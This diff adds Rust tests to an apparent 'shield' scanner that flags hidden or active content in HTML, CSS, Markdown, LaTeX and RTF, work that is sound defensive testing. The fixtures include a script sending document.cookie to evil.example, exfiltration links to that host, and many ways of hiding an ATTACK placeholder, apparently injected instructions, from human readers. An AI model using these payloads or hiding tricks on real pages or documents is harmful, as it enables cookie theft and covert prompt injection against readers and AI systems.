@@ -282,3 +282,148 @@ fn character_references_decode_to_the_text_that_a_browser_shows() {
         assert_eq!(crate::shield::markup::decode_entities(raw), text, "{raw}");
     }
 }
+
+#[test]
+fn html5_abrupt_empty_comments_do_not_hide_active_content() {
+    assert_rule(
+        page("<!--><script>fetch(\"https://evil.example/?c=\"+document.cookie)</script><!-- -->")
+            .as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-HTML-ACTIVE",
+    );
+    assert_rule(
+        page("<!--><img src=\"https://evil.example/?exfil=1\"><!-- -->").as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-EXFIL-LINK",
+    );
+}
+
+#[test]
+fn html5_bogus_comments_and_svg_desc_are_scanned() {
+    assert_rule(
+        page(&format!("<! {ATTACK} >")).as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-HTML-COMMENT",
+    );
+    assert_rule(
+        page(&format!("<? {ATTACK} ?>")).as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-HTML-COMMENT",
+    );
+    assert_rule(
+        page(&format!("<svg><desc>{ATTACK}</desc></svg>")).as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-HTML-HIDDEN",
+    );
+}
+
+#[test]
+fn css_string_brace_does_not_desync_following_rules() {
+    let brace_desync = page(&format!(
+        "<style>.a{{content:\"{{\"}}.h{{display:none}}</style><div class=\"h\">{ATTACK}</div>"
+    ));
+    assert_rule(
+        brace_desync.as_bytes(),
+        Some(FormatId::Html),
+        "SHIELD-HTML-HIDDEN",
+    );
+}
+
+#[test]
+fn css_escapes_tabs_color4_and_layout_hiding_are_detected() {
+    for style in [
+        "dis\\70 lay:none",
+        "display:\\6e one",
+        "color:rgb(255\t255\t255)",
+        "color:oklch(1 0 0)",
+        "color:hwb(0 100% 0%)",
+        "color:color(srgb 1 1 1)",
+        "filter:opacity(0)",
+        "font:0px sans-serif",
+        "position:absolute;bottom:-9999px",
+        "position:absolute;right:-9999px",
+        "clip-path:rect(0 0 0 0)",
+    ] {
+        let html = page(&format!("<span style=\"{style}\">{ATTACK}</span>"));
+        assert_rule(html.as_bytes(), Some(FormatId::Html), "SHIELD-HTML-HIDDEN");
+    }
+    for visible_style in [
+        "clip-path:rect(0px 100px 100px 0px)",
+        "font:italic 400 14px/1.5 sans-serif",
+        "color:oklch(0.2 0 0)",
+    ] {
+        let html = page(&format!(
+            "<span style=\"{visible_style}\">Visible text</span>"
+        ));
+        assert_clean(html.as_bytes(), Some(FormatId::Html));
+    }
+}
+
+#[test]
+fn markdown_multiline_and_angle_bracket_definitions_are_scanned() {
+    let md_multiline = "[ref]:\nhttps://evil.example/?exfil=1\n\n![x][ref]\n";
+    assert_rule(
+        md_multiline.as_bytes(),
+        Some(FormatId::Markdown),
+        "SHIELD-EXFIL-LINK",
+    );
+    let md_multiline_title = format!("[ref]: https://example.org\n\"{ATTACK}\"\n\n[x][ref]\n");
+    assert_rule(
+        md_multiline_title.as_bytes(),
+        Some(FormatId::Markdown),
+        "SHIELD-MD-HIDDEN",
+    );
+    let md_angle = format!("[ref]: <https://example.org/a b> \"{ATTACK}\"\n\n[x][ref]\n");
+    assert_rule(
+        md_angle.as_bytes(),
+        Some(FormatId::Markdown),
+        "SHIELD-MD-HIDDEN",
+    );
+}
+
+#[test]
+fn latex_comment_braces_if0_and_resizebox_are_detected() {
+    let tex_comment_brace = format!("Report.\n\\textcolor{{white}}{{% }}\n{ATTACK}}}\n");
+    assert_rule(
+        tex_comment_brace.as_bytes(),
+        Some(FormatId::Latex),
+        "SHIELD-TEX-HIDDEN",
+    );
+    let tex_comment_arg = format!("Report.\n\\textcolor%\n{{white}}{{{ATTACK}}}\n");
+    assert_rule(
+        tex_comment_arg.as_bytes(),
+        Some(FormatId::Latex),
+        "SHIELD-TEX-HIDDEN",
+    );
+    let tex_if0 = format!("Report.\n\\if0 {ATTACK} \\fi\n");
+    assert_rule(
+        tex_if0.as_bytes(),
+        Some(FormatId::Latex),
+        "SHIELD-MARKUP-COMMENT",
+    );
+    let tex_resize = format!("Report.\n\\resizebox{{0pt}}{{!}}{{{ATTACK}}}\n");
+    assert_rule(
+        tex_resize.as_bytes(),
+        Some(FormatId::Latex),
+        "SHIELD-TEX-HIDDEN",
+    );
+}
+
+#[test]
+fn rtf_black_on_black_and_metadata_groups_are_detected() {
+    let rtf_black =
+        format!("{{\\rtf1\\ansi{{\\colortbl;\\red0\\green0\\blue0;}}\\cf0\\highlight1 {ATTACK}}}");
+    assert_rule(
+        rtf_black.as_bytes(),
+        Some(FormatId::Rtf),
+        "SHIELD-RTF-HIDDEN",
+    );
+    let rtf_bkmk = format!("{{\\rtf1\\ansi Report. {{\\*\\bkmkstart {ATTACK}}}}}");
+    assert_suspicious(rtf_bkmk.as_bytes(), Some(FormatId::Rtf));
+    let rtf_sp = format!(
+        "{{\\rtf1\\ansi Report. {{\\shp{{\\*\\shpinst{{\\sp{{\\sn wzDescription}}{{\\sv {ATTACK}}}}}}}}}}}"
+    );
+    assert_suspicious(rtf_sp.as_bytes(), Some(FormatId::Rtf));
+    let rtf_fonttbl = format!("{{\\rtf1\\ansi{{\\fonttbl{{\\f0 {ATTACK};}}}} Report.}}");
+    assert_suspicious(rtf_fonttbl.as_bytes(), Some(FormatId::Rtf));
+}
